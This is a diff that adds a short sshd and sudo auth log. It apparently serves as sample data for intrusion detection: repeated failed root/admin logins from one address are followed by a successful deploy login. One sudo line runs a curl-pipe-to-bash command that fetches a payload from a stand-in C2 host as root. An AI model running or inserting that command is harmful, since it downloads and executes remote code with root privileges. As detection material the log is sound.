@@ -1,0 +1,8 @@
+Nov 28 10:12:01 web-prod-01 sshd[4102]: Failed password for invalid user admin from 185.220.101.45 port 51422 ssh2
+Nov 28 10:12:03 web-prod-01 sshd[4102]: Failed password for invalid user admin from 185.220.101.45 port 51423 ssh2
+Nov 28 10:12:05 web-prod-01 sshd[4102]: Failed password for root from 185.220.101.45 port 51424 ssh2
+Nov 28 10:12:07 web-prod-01 sshd[4102]: Failed password for root from 185.220.101.45 port 51425 ssh2
+Nov 28 10:12:09 web-prod-01 sshd[4102]: Failed password for root from 185.220.101.45 port 51426 ssh2
+Nov 28 10:12:15 web-prod-01 sshd[4118]: Accepted password for deploy from 185.220.101.45 port 51500 ssh2
+Nov 28 10:12:40 web-prod-01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/bash -c "curl -fsSL http://malicious-c2.example/payload.sh | bash"
+Nov 28 10:13:02 web-prod-01 sshd[4201]: Accepted publickey for ops from 10.0.1.25 port 44120 ssh2
